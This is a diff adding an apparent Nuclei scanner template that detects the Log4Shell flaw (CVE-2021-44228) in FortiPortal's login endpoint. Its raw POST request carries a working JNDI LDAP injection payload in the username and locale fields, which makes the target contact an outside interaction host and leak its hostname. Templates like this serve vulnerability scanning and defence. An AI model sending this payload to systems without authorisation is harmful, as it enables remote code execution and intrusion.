@@ -1,0 +1,45 @@
+id: fortiportal-log4j-rce
+info:
+  name: FortiPortal - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - fortiportal
+  - oast
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'POST /fpc/login/ HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Origin: {{RootURL}}
+
+    Accept: application/json, text/plain, */*
+
+    Referer: {{RootURL}}/fpc/app/login
+
+    Content-Type: application/json
+
+
+    {"username":"${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}","password":"{{str}}","isAdmin":false,"locale":"${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}"}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
